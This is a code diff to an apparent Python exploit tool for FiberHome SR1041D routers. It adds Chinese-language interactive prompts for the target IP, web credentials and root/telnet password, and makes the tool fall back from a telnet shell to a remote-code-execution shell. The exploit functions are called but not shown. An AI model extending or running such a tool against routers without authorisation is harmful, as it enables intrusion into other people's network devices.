@@ -174,6 +174,24 @@ def login_candidates(args, accounts):
     return result
 
 
+def ask(prompt):
+    try:
+        return input(prompt).strip()
+    except (EOFError, KeyboardInterrupt):
+        print()
+        return ""
+
+
+def ask_secret(prompt):
+    try:
+        if sys.stdin.isatty():
+            return getpass.getpass(prompt)
+        return input(prompt).strip()
+    except (EOFError, KeyboardInterrupt):
+        print()
+        return ""
+
+
 def write_private(path, data):
     if isinstance(data, bytes):
         path.write_bytes(data)
@@ -215,7 +233,8 @@ def rce_shell(base, host, timeout):
 
 def main():
     parser = argparse.ArgumentParser(description="FiberHome SR1041D one-shot vulnerability scanner and shell")
-    parser.add_argument("target", help="router IP or URL")
+    parser.add_argument("target", nargs="?", help="router IP or URL")
+    parser.add_argument("-i", "--interactive", action="store_true", help="prompt for missing values")
     parser.add_argument("--web-user", "--username", dest="web_user", help="Web username")
     parser.add_argument("--web-password", "--password", dest="web_password", help="Web password")
     parser.add_argument("--root-password", "--root-pass", dest="root_password", help="root/telnet password")
@@ -227,14 +246,25 @@ def main():
     shell_group.add_argument("--shell", dest="shell", action="store_true", default=None, help="open a shell after scanning")
     shell_group.add_argument("--no-shell", dest="shell", action="store_false", help="do not open a shell")
     args = parser.parse_args()
+    interactive = args.interactive or args.target is None
+    if interactive and not args.target:
+        while True:
+            args.target = ask("请输入路由器 IP: ")
+            if args.target:
+                break
+            print("IP 不能为空")
+            if not sys.stdin.isatty():
+                parser.error("target is required")
+    if not args.target:
+        parser.error("target is required")
 
     base, host = normalize_target(args.target)
     web_user = args.web_user or os.environ.get("ROUTER_USER")
     web_password = args.web_password or os.environ.get("ROUTER_PASS")
     root_password = args.root_password or os.environ.get("TARGET_PASS")
     telnet_key = args.telnet_key or os.environ.get("TELNET_KEY")
-    if web_user and not web_password and sys.stdin.isatty():
-        web_password = getpass.getpass("web password: ")
+    if interactive and web_user and not web_password:
+        web_password = ask_secret("Web 密码: ")
 
     stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
     slug = re.sub(r"[^A-Za-z0-9_.-]+", "_", host)
@@ -305,6 +335,13 @@ def main():
             report["findings"]["config"] = {"extracted": False, "sample": config_output[:500]}
             print("[-] config: extraction failed")
 
+    if interactive and not accounts and not (web_user and web_password):
+        web_user = ask("Web 用户名（留空跳过 Web 登录）: ")
+        if web_user:
+            web_password = ask_secret("Web 密码: ")
+    args.web_user = web_user
+    args.web_password = web_password
+
     login_result = None
     candidates = login_candidates(args, accounts)
     for username, password, source in candidates:
@@ -347,9 +384,18 @@ def main():
     interactive_shell = args.shell if args.shell is not None else sys.stdin.isatty()
     if not interactive_shell:
         return 0
+    if interactive and not root_password and (rce_ok or telnet_open or telnet_key):
+        label = "root/telnet 密码（留空用 RCE shell）: " if rce_ok else "root/telnet 密码（留空跳过 shell）: "
+        root_password = ask_secret(label)
     if root_password and (telnet_open or telnet_key):
         print("[+] opening telnet shell")
-        return telnet_shell(host, root_password, telnet_key)
+        code = telnet_shell(host, root_password, telnet_key)
+        if code == 0:
+            return 0
+        if rce_ok:
+            print("[+] falling back to RCE shell")
+            return rce_shell(base, host, args.timeout)
+        return code
     if rce_ok:
         return rce_shell(base, host, args.timeout)
     if root_password:
